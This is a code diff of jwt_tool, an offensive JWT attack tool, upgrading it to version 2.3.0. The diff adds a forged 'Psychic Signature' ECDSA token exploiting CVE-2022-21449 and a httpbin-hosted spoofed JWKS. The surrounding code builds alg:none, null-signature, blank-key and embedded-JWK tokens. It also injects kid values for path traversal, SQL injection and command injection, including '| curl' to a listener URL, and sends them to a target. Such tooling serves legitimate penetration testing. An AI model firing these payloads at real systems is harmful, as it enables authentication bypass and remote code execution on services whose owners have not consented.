@@ -1,13 +1,13 @@
 #!/usr/bin/env python3
 #
-# JWT_Tool version 2.2.4 (08_07_2021)
+# JWT_Tool version 2.3.0 (01_05_2025)
 # Written by Andy Tyler (@ticarpi)
 # Please use responsibly...
 # Software URL: https://github.com/ticarpi/jwt_tool
 # Web: https://www.ticarpi.com
 # Twitter: @ticarpi
 
-jwttoolvers = "2.2.4"
+jwttoolvers = "2.3.0"
 import ssl
 import sys
 import os
@@ -17,11 +17,14 @@ import hmac
 import base64
 import json
 import random
+from urllib.parse import urljoin, urlparse
 import argparse
 from datetime import datetime
 import configparser
 from http.cookies import SimpleCookie
 from collections import OrderedDict
+from ratelimit import limits, RateLimitException, sleep_and_retry
+
 try:
     from Cryptodome.Signature import PKCS1_v1_5, DSS, pss
     from Cryptodome.Hash import SHA256, SHA384, SHA512
@@ -51,16 +54,30 @@ except:
 # import colorama
 # colorama.init()
 
+# CONSTANTS
+DEFAULT_RATE_LIMIT  = 999999999
+DEFAULT_RATE_PERIOD = 60
+
 def cprintc(textval, colval):
     if not args.bare:
         cprint(textval, colval)
 
 def createConfig():
-    privKeyName = "jwttool_custom_private_RSA.pem"
-    pubkeyName = "jwttool_custom_public_RSA.pem"
-    ecprivKeyName = "jwttool_custom_private_EC.pem"
-    ecpubkeyName = "jwttool_custom_public_EC.pem"
-    jwksName = "jwttool_custom_jwks.json"
+    privKeyName = path+"/jwttool_custom_private_RSA.pem"
+    pubkeyName = path+"/jwttool_custom_public_RSA.pem"
+    ecprivKeyName = path+"/jwttool_custom_private_EC.pem"
+    ecpubkeyName = path+"/jwttool_custom_public_EC.pem"
+    jwksName = path+"/jwttool_custom_jwks.json"
+    proxyHost = "127.0.0.1"
+    config = configparser.ConfigParser(allow_no_value=True)
+    config.optionxform = str
+    config['crypto'] = {'pubkey': pubkeyName,
+        'privkey': privKeyName,
+        'ecpubkey': ecpubkeyName,
+        'ecprivkey': ecprivKeyName,
+        'jwks': jwksName}
+    config['customising'] = {'useragent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) jwt_tool',
+        'jwks_kid': 'jwt_tool'}
     if (os.path.isfile(privKeyName)) and (os.path.isfile(pubkeyName)) and (os.path.isfile(ecprivKeyName)) and (os.path.isfile(ecpubkeyName)) and (os.path.isfile(jwksName)):
         cprintc("Found existing Public and Private Keys - using these...", "cyan")
         origjwks = open(jwksName, "r").read()
@@ -88,27 +105,21 @@ def createConfig():
         fulljwks = json.dumps(jwksout,separators=(",",":"), indent=4)
         with open(jwksName, 'w') as test_jwks_out:
                 test_jwks_out.write(fulljwks)
-        jwks_b64 = base64.b64encode(fulljwks.encode('ascii'))
-    config = configparser.ConfigParser(allow_no_value=True)
-    config.optionxform = str
-    config['crypto'] = {'pubkey': pubkeyName,
-        'privkey': privKeyName,
-        'ecpubkey': ecpubkeyName,
-        'ecprivkey': ecprivKeyName,
-        'jwks': jwksName}
+        jwks_b64 = base64.urlsafe_b64encode(fulljwks.encode('ascii'))
     config['services'] = {'jwt_tool_version': jwttoolvers,
-        '# To disable the proxy option set this value to: False (no quotes)': None, 'proxy': 'localhost:8080',
+        '# To disable the proxy option set this value to: False (no quotes). For Docker installations with a Windows host OS set this to: "host.docker.internal:8080"': None, 'proxy': proxyHost+':8080',
+        '# To disable following redirects set this value to: False (no quotes)': None, 'redir': 'True',
         '# Set this to the URL you are hosting your custom JWKS file (jwttool_custom_jwks.json) - your own server, or maybe use this cheeky reflective URL (https://httpbin.org/base64/{base64-encoded_JWKS_here})': None,
-        'jwksloc': 'https://httpbin.org/base64/'+jwks_b64.decode(),
+        'jwksloc': '',
+        'jwksdynamic': 'https://httpbin.org/base64/'+jwks_b64.decode(),
         '# Set this to the base URL of a Collaborator server, somewhere you can read live logs, a Request Bin etc.': None, 'httplistener': ''}
-    config['customising'] = {'useragent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) jwt_tool',
-        'jwks_kid': 'jwt_tool'}
     config['input'] = {'wordlist': 'jwt-common.txt',
         'commonHeaders': 'common-headers.txt',
         'commonPayloads': 'common-payloads.txt'}
     config['argvals'] = {'# Set at runtime - changes here are ignored': None,
         'sigType': '',
         'targetUrl': '',
+        'rate': str(DEFAULT_RATE_LIMIT),
         'cookies': '',
         'key': '',
         'keyList': '',
@@ -133,6 +144,9 @@ def createConfig():
     cprintc("Make sure to set the \"httplistener\" value to a URL you can monitor to enable out-of-band checks.", "cyan")
     exit(1)
 
+
+@sleep_and_retry
+@limits(calls=DEFAULT_RATE_LIMIT, period=DEFAULT_RATE_PERIOD)
 def sendToken(token, cookiedict, track, headertoken="", postdata=None):
     if not postdata:
         postdata = config['argvals']['postData']
@@ -143,22 +157,26 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
             headerName, headerVal = eachHeader.split(":",1)
             headers[headerName] = headerVal.lstrip(" ")
     try:
+        if config['services']['redir'] == "True":
+            redirBool = True
+        else:
+            redirBool = False
         if config['services']['proxy'] == "False":
             if postdata:
-                response = requests.post(url, data=postdata, headers=headers, cookies=cookiedict, proxies=False, verify=False)
+                response = requests.post(url, data=postdata, headers=headers, cookies=cookiedict, proxies=False, verify=False, allow_redirects=redirBool)
             else:
-                response = requests.get(url, headers=headers, cookies=cookiedict, proxies=False, verify=False)
+                response = requests.get(url, headers=headers, cookies=cookiedict, proxies=False, verify=False, allow_redirects=redirBool)
         else:
             proxies = {'http': 'http://'+config['services']['proxy'], 'https': 'http://'+config['services']['proxy']}
             if postdata:
-                response = requests.post(url, data=postdata, headers=headers, cookies=cookiedict, proxies=proxies, verify=False)
+                response = requests.post(url, data=postdata, headers=headers, cookies=cookiedict, proxies=proxies, verify=False, allow_redirects=redirBool)
             else:
-                response = requests.get(url, headers=headers, cookies=cookiedict, proxies=proxies, verify=False)
+                response = requests.get(url, headers=headers, cookies=cookiedict, proxies=proxies, verify=False, allow_redirects=redirBool)
         if int(response.elapsed.total_seconds()) >= 9:
             cprintc("HTTP response took about 10 seconds or more - could be a sign of a bug or vulnerability", "cyan")
         return [response.status_code, len(response.content), response.content]
     except requests.exceptions.ProxyError as err:
-        cprintc("[ERROR] ProxyError - check proxy is up and not set to tamper with requests\n"+str(err), "red")
+        cprintc("[ERROR] ProxyError - check proxy is up and not set to tamper with requests\n(If proxy is not needed disable this with -np on the commandline.)\n"+str(err), "red")
         exit(1)
 
 def parse_dict_cookies(value):
@@ -177,7 +195,7 @@ def parse_dict_cookies(value):
 def strip_dict_cookies(value):
     cookiestring = ""
     for item in value.split(';'):
-        if re.search('eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', item):
+        if re.search(r'eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', item):
             continue
         else:
             cookiestring += "; "+item
@@ -190,7 +208,7 @@ def jwtOut(token, fromMod, desc=""):
     logID = "jwttool_"+hashlib.md5(idFrag.encode()).hexdigest()
     if config['argvals']['targetUrl'] != "":
         curTargetUrl = config['argvals']['targetUrl']
-        p = re.compile('eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*')
+        p = re.compile(r'eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*')
 
         if config['argvals']['headerloc'] == "cookies":
             cookietoken = p.subn(token, config['argvals']['cookies'], 0)
@@ -224,9 +242,9 @@ def jwtOut(token, fromMod, desc=""):
         except:
             cookiedict = {}
 
-        
 
-        # Check if token was included in substitution 
+
+        # Check if token was included in substitution
         if cookietoken[1] == 1 or headertoken[1] == 1 or posttoken[1]:
             resData = sendToken(token, cookiedict, logID, headertoken[0], posttoken[0])
         else:
@@ -278,6 +296,11 @@ def buildHead(alg, headDict):
 def checkNullSig(contents):
     jwtNull = contents.decode()+"."
     return jwtNull
+
+def checkPsySig(headDict, paylB64):
+    newHead = buildHead('ES256', headDict)
+    jwtPsy = newHead+"."+paylB64+".MAYCAQACAQA"
+    return jwtPsy
 
 def checkAlgNone(headDict, paylB64):
     alg1 = "none"
@@ -527,7 +550,7 @@ def signingToken(newheadDict, newpaylDict):
 def checkSig(sig, contents, key):
     quiet = False
     if key == "":
-        cprintc("Type in the key to test", white)
+        cprintc("Type in the key to test", "white")
         key = input("> ")
     testKey(key.encode(), sig, contents, headDict, quiet)
 
@@ -670,7 +693,7 @@ def testKey(key, sig, contents, headDict, quiet):
             cprintc("[+] CORRECT key found:\n"+key.decode('UTF-8'), "green")
         else:
             cprintc("[+] "+key.decode('UTF-8')+" is the CORRECT key!", "green")
-        cprintc("You can tamper/fuzz the token contents (-T/-I) and sign it using:\npython3 jwt_tool.py [options here] -S "+str(headDict["alg"])+" -p \""+key.decode('UTF-8')+"\"", "cyan")
+        cprintc("You can tamper/fuzz the token contents (-T/-I) and sign it using:\npython3 jwt_tool.py [options here] -S "+str(headDict["alg"]).lower()+" -p \""+key.decode('UTF-8')+"\"", "cyan")
         return cracked
     else:
         cracked = False
@@ -716,7 +739,7 @@ def signTokenHS(headDict, paylDict, key, hashLength):
         newSig = base64.urlsafe_b64encode(hmac.new(key.encode(),newContents.encode(),hashlib.sha256).digest()).decode('UTF-8').strip("=")
     return newSig, newContents
 
-def buildJWKS(n, e, kid):                                       
+def buildJWKS(n, e, kid):
     newjwks = {}
     newjwks["kty"] = "RSA"
     newjwks["kid"] = kid
@@ -767,9 +790,13 @@ def jwksEmbed(newheadDict, newpaylDict):
     new_key = RSA.importKey(pubKey)
     n = base64.urlsafe_b64encode(new_key.n.to_bytes(256, byteorder='big'))
     e = base64.urlsafe_b64encode(new_key.e.to_bytes(3, byteorder='big'))
-    newjwks = buildJWKS(n, e, "jwt_tool")
+    newjwks = buildJWKS(n, e, config['customising']['jwks_kid'])
     newHead["jwk"] = newjwks
     newHead["alg"] = "RS256"
+
+    if "kid" in newHead:
+        newHead["kid"] = "jwt_tool"
+
     key = privKey
     # key = RSA.importKey(privKey)
     newContents = genContents(newHead, newpaylDict)
@@ -1276,7 +1303,7 @@ def rejigToken(headDict, paylDict, sig):
                     cprintc("    [+] "+subclaim+" = null", "green")
                 elif headDict[claim][subclaim] == True:
                     cprintc("    [+] "+subclaim+" = true", "green")
-                elif headDict[claim][subclaim] == False: 
+                elif headDict[claim][subclaim] == False:
                     cprintc("    [+] "+subclaim+" = false", "green")
                 elif type(headDict[claim][subclaim]) == str:
                     cprintc("    [+] "+subclaim+" = \""+str(headDict[claim][subclaim])+"\"", "green")
@@ -1334,16 +1361,16 @@ def searchLog(logID):
     with open(logFilename, 'r') as logFile:
         logLine = logFile.readline()
         while logLine:
-            if re.search('^'+logID, logLine):
+            if re.search(r'^'+logID, logLine):
                 qResult = logLine
                 break
             else:
                 logLine = logFile.readline()
         if qResult:
-            qOutput = re.sub(' - eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', '', qResult)
+            qOutput = re.sub(r' - eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', '', qResult)
             qOutput = re.sub(logID+' - ', '', qOutput)
             try:
-                jwt = re.findall('eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', qResult)[-1]
+                jwt = re.findall(r'eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*', qResult)[-1]
             except:
                 cprintc("JWT not included in log", "red")
                 exit(1)
@@ -1369,10 +1396,10 @@ def scanModePlaybook():
     cprintc("\nLAUNCHING SCAN: JWT Attack Playbook", "magenta")
     origalg = headDict["alg"]
     # No token
-    tmpCookies = config['argvals']['cookies']
+    tmpCookies = config['argvals']['cookies'].replace('%', '%%')
     tmpHeader = config['argvals']['header']
     if config['argvals']['headerloc'] == "cookies":
-        config['argvals']['cookies'] = strip_dict_cookies(config['argvals']['cookies'])
+        config['argvals']['cookies'] = strip_dict_cookies(config['argvals']['cookies'].replace('%', '%%'))
     elif config['argvals']['headerloc'] == "headers":
         config['argvals']['header'] = ""
     config['argvals']['overridesub'] = "true"
@@ -1396,7 +1423,10 @@ def scanModePlaybook():
     newSig, newContents = signTokenHS(headDict, paylDict, key, 256)
     jwtBlankPw = newContents+"."+newSig
     jwtOut(jwtBlankPw, "Exploit: Blank password accepted in signature (-X b)", "This token can exploit a hard-coded blank password in the config")
-    # Exploit: null signature      
+    # Exploit: Psychic Signature for ECDSA (CVE-2022-21449)
+    psySig = checkPsySig(headDict, paylB64)
+    jwtOut(psySig, "Exploit: 'Psychic Signature' accepted in ECDSA signing (-X p)", "Testing if the ECDSA signing process can be fooled (CVE-2022-21449)")
+    # Exploit: null signature
     jwtNull = checkNullSig(contents)
     jwtOut(jwtNull, "Exploit: Null signature (-X n)", "This token was sent to check if a null signature can bypass checks")
     # Exploit: alg:none
@@ -1426,9 +1456,12 @@ def scanModePlaybook():
         origjku = headDict["jku"]
     except:
         origjku = False
-    jku = config['services']['jwksloc']
+        if config['services']['jwksloc']:
+            jku = config['services']['jwksloc']
+        else:
+            jku = config['services']['jwksdynamic']
     newContents, newSig = exportJWKS(jku)
-    jwtOut(newContents+"."+newSig, "Exploit: Spoof JWKS (-X s)", "Signed with JWKS at "+config['services']['jwksloc'])
+    jwtOut(newContents+"."+newSig, "Exploit: Spoof JWKS (-X s)", "Signed with JWKS at "+jku)
     if origjku:
         headDict["jku"] = origjku
     else:
@@ -1441,32 +1474,32 @@ def scanModePlaybook():
         origkid = False
     # kid inject: blank field, sign with null
     newheadDict, newHeadB64 = injectheaderclaim("kid", "")
-    key = open("null.txt").read()
+    key = open(path+"/null.txt").read()
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - null-signed with blank kid")
     # kid inject: path traversal - known path - check for robots.txt, sign with variations of location
     newheadDict, newHeadB64 = injectheaderclaim("kid", "../../../../../../dev/null")
-    key = open("null.txt").read()
+    key = open(path+"/null.txt").read()
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - null-signed with kid=\"[path traversal]/dev/null\"")
     newheadDict, newHeadB64 = injectheaderclaim("kid", "/dev/null")
-    key = open("null.txt").read()
+    key = open(path+"/null.txt").read()
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - null-signed with kid=\"/dev/null\"")
     # kid inject: path traversal - bad path - sign with null
     newheadDict, newHeadB64 = injectheaderclaim("kid", "/invalid_path")
-    key = open("null.txt").read()
+    key = open(path+"/null.txt").read()
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - null-signed with kid=\"/invalid_path\"")
     # kid inject: RCE - sign with null
     newheadDict, newHeadB64 = injectheaderclaim("kid", "|sleep 10")
-    key = open("null.txt").read()
+    key = open(path+"/null.txt").read()
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - RCE attempt - SLEEP 10 (did this request pause?)")
     if config['services']['httplistener']:
         injectUrl = config['services']['httplistener']+"/RCE_in_kid"
         newheadDict, newHeadB64 = injectheaderclaim("kid", "| curl "+injectUrl)
-        key = open("null.txt").read()
+        key = open(path+"/null.txt").read()
         newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
         jwtOut(newContents+"."+newSig, "Injected kid claim - RCE attempt - curl "+injectUrl+" (did this URL get accessed?)")
     # kid inject: SQLi explicit value
@@ -1474,7 +1507,7 @@ def scanModePlaybook():
     key = "1"
     newSig, newContents = signTokenHS(newheadDict, paylDict, key, 256)
     jwtOut(newContents+"."+newSig, "Injected kid claim - signed with secret = '1' from SQLi")
-    # kid testing... end  
+    # kid testing... end
     if origkid:
         headDict["kid"] = origkid
     else:
@@ -1491,7 +1524,7 @@ def scanModePlaybook():
     else:
         cprintc("External service interactions not tested - enter listener URL into 'jwtconf.ini' to try this option", "red")
     # Accept Common HMAC secret (as alterative signature)
-    with open(config['input']['wordlist']) as commonPassList:
+    with open(config['input']['wordlist'], "r", encoding='utf-8', errors='ignore') as commonPassList:
         commonPass = commonPassList.readline().rstrip()
         while commonPass:
             newSig, newContents = signTokenHS(headDict, paylDict, commonPass, 256)
@@ -1555,7 +1588,7 @@ def scanModeCommonClaims():
     injectCommonClaims(False)
     injectCommonClaims("jwt_tool")
     injectCommonClaims(0)
-    
+
     cprintc("Scanning mode completed: review the above results.\n", "magenta")
 
 def injectCommonClaims(contentVal):
@@ -1712,37 +1745,34 @@ def runExploits():
             for noneTok in zippedToks:
                 desc = "EXPLOIT: "+zippedToks[noneTok]+" - this is an exploit targeting the debug feature that allows a token to have no signature\n(This will only be valid on unpatched implementations of JWT.)"
                 jwtOut(noneTok, "Exploit: "+zippedToks[noneTok], desc)
-            # exit(1)
         elif args.exploit == "n":
             jwtNull = checkNullSig(contents)
             desc = "EXPLOIT: null signature\n(This will only be valid on unpatched implementations of JWT.)"
             jwtOut(jwtNull, "Exploit: Null signature", desc)
-            # exit(1)
+        elif args.exploit == "p":
+            jwtPsy = checkPsySig(headDict, paylB64)
+            desc = "EXPLOIT: Psychic Signature (CVE-2022-21449)\n(This will only be valid on unpatched implementations of JWT.)"
+            jwtOut(jwtPsy, "Exploit: Psychic Signature (CVE-2022-21449)", desc)
         elif args.exploit == "b":
             key = ""
             newSig, newContents = signTokenHS(headDict, paylDict, key, 256)
             jwtBlankPw = newContents+"."+newSig
             desc = "EXPLOIT: Blank password accepted in signature\n(This will only be valid on unpatched implementations of JWT.)"
             jwtOut(jwtBlankPw, "Exploit: Blank password accepted in signature", desc)
-            # exit(1)
         elif args.exploit == "i":
             newSig, newContents = jwksEmbed(headDict, paylDict)
             desc = "EXPLOIT: injected JWKS\n(This will only be valid on unpatched implementations of JWT.)"
             jwtOut(newContents+"."+newSig, "Injected JWKS", desc)
-            # exit(1)
         elif args.exploit == "s":
             if config['services']['jwksloc']:
                 jku = config['services']['jwksloc']
-                newContents, newSig = exportJWKS(jku)
-                if config['services']['jwksloc'] == args.jwksurl:
-                    cprintc("Paste this JWKS into a file at the following location before submitting token request: "+jku+"\n(JWKS file used: "+config['crypto']['jwks']+")\n"+str(config['crypto']['jwks'])+"", "cyan")
-                desc = "Signed with JWKS at "+config['services']['jwksloc']
-                jwtOut(newContents+"."+newSig, "Spoof JWKS", desc)          
-                # exit(1)
             else:
-                cprintc("No URL provided to spoof the JWKS (-u)\n", "red")
-                parser.print_usage()
-            # exit(1)
+                jku = config['services']['jwksdynamic']
+            newContents, newSig = exportJWKS(jku)
+            if config['services']['jwksloc'] and config['services']['jwksloc'] == args.jwksurl:
+                cprintc("Paste this JWKS into a file at the following location before submitting token request: "+jku+"\n(JWKS file used: "+config['crypto']['jwks']+")\n"+str(config['crypto']['jwks'])+"", "cyan")
+            desc = "Signed with JWKS at "+jku
+            jwtOut(newContents+"."+newSig, "Spoof JWKS", desc)
         elif args.exploit == "k":
             if config['crypto']['pubkey']:
                 newTok, newSig = checkPubKeyExploit(headDict, paylB64, config['crypto']['pubkey'])
@@ -1751,7 +1781,6 @@ def runExploits():
             else:
                 cprintc("No Public Key provided (-pk)\n", "red")
                 parser.print_usage()
-            # exit(1)
 
 def runActions():
     if args.tamper:
@@ -1807,15 +1836,15 @@ def runActions():
 
 def printLogo():
     print()
-    print("   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\                  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ ")
-    print("   \__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __| \__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __|                 \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
-    print("      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
-    print("      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
-    print("\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  _\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
+    print("   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\                  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ ")
+    print("   \\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __| \\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __|                 \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
+    print("      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
+    print("      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
+    print("\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  _\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
     print("\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  / \\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |")
